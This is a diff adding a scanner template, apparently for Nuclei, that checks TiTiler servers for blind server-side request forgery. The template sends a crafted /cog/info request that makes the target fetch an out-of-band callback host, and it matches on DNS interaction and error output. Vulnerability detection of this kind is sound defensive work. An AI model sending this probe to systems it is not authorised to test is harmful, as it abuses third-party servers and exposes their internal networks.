@@ -1,0 +1,25 @@
+id: titiler-ssrf
+info:
+  name: TiTiler - Blind Server Side Request Forgery
+  severity: high
+  tags:
+  - titiler
+  - oast
+  - obb
+  - ssrf
+  - vuln
+requests:
+- raw:
+  - 'GET /cog/info?url=http://{{interactsh-url}} HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 500
+    - contains(interactsh_protocol, "dns")
+    - contains(body, "<imageAttributes> in document")
+    condition: and
